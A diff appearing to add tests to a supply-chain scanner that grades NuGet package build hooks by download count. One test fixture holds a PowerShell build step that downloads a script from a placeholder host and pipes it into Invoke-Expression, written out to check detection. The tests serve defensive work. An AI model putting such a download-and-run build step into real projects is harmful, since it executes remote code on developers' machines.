@@ -369,3 +369,32 @@ test('a repo whose only .NET file is nuget.config is checked but not labelled a 
   assert.equal(r.result.found, false)
   assert.ok(r.findings.some(f => f.id === 'NUGET-SOURCE' && f.severity === 'high'), ids(r.findings))
 })
+
+// Reputation (found by scanning real .NET repos: MinVer, Shouldly, StyleCop, PolySharp made Polly, AutoMapper
+// and MediatR FAIL). A verified prefix or a well-established download count makes a package's build steps a
+// note; the campaign's shape from a little-known package stays a FAIL, and dangerous shapes always do.
+test('a well-established package that runs its own DLL on build (MinVer) is only noted; the same from a little-known package is a FAIL', async () => {
+  const targets = '<Project><Target Name="MinVer" BeforeTargets="CoreCompile"><Exec Command="dotnet &quot;$(MSBuildThisFileDirectory)../minver/MinVer.dll&quot;" /></Target></Project>'
+  const pkg = makeNupkg({ id: 'MinVer', version: '6.0.0', files: { 'build/MinVer.targets': targets, 'minver/MinVer.dll': Buffer.from('MZ') } })
+  const files = { 'A.csproj': proj('<PackageReference Include="MinVer" Version="6.0.0" />') }
+  const popular = await scan(files, { packages: { 'MinVer@6.0.0': pkg }, downloads: { MinVer: 30_000_000 } })
+  assert.ok(!popular.findings.some(f => f.id === 'DEP-NUGET-BUILD-HOOK'), ids(popular.findings))
+  assert.ok(popular.findings.some(f => f.id === 'DEP-NUGET-KNOWN-HOOKS' && f.severity === 'info'), ids(popular.findings))
+  const fresh = await scan(files, { packages: { 'MinVer@6.0.0': pkg }, downloads: { MinVer: 300 } })
+  assert.ok(fresh.findings.some(f => f.id === 'DEP-NUGET-BUILD-HOOK' && f.severity === 'high' && /300 downloads/.test(f.detail)), ids(fresh.findings))
+})
+
+test('a download-and-run build step is a FAIL however many downloads the package has', async () => {
+  const pkg = makeNupkg({ id: 'Popular.Tool', version: '1.0.0', files: {
+    'build/Popular.Tool.targets': `<Project><Target Name="X" AfterTargets="Build"><Exec Command="powershell -c &quot;iwr https://x.invalid/a.ps1 | ${j('ie', 'x')}&quot;" /></Target></Project>` } })
+  const r = await scan({ 'A.csproj': proj('<PackageReference Include="Popular.Tool" Version="1.0.0" />') }, { packages: { 'Popular.Tool@1.0.0': pkg }, downloads: { 'Popular.Tool': 50_000_000 } })
+  assert.ok(r.findings.some(f => f.id === 'DEP-NUGET-BUILD-HOOK' && f.severity === 'high'), ids(r.findings))
+})
+
+test('analyzers and install scripts from well-established packages are noted, from little-known ones a warning', async () => {
+  const pkg = id => makeNupkg({ id, version: '1.0.0', files: { [`analyzers/dotnet/cs/${id}.dll`]: Buffer.from('MZ'), 'tools/install.ps1': 'Write-Host hi' } })
+  const files = { 'A.csproj': proj('<PackageReference Include="Big.Gen" Version="1.0.0" /><PackageReference Include="Tiny.Gen" Version="1.0.0" />') }
+  const r = await scan(files, { packages: { 'Big.Gen@1.0.0': pkg('Big.Gen'), 'Tiny.Gen@1.0.0': pkg('Tiny.Gen') }, downloads: { 'Big.Gen': 40_000_000, 'Tiny.Gen': 120 } })
+  assert.ok(!r.findings.some(f => /DEP-NUGET-(ANALYZER|PS-SCRIPT)/.test(f.id) && /Big\.Gen/.test(f.evidence)), ids(r.findings))
+  assert.ok(r.findings.some(f => f.id === 'DEP-NUGET-ANALYZER' && f.severity === 'medium' && /Tiny\.Gen/.test(f.evidence)), ids(r.findings))
+})
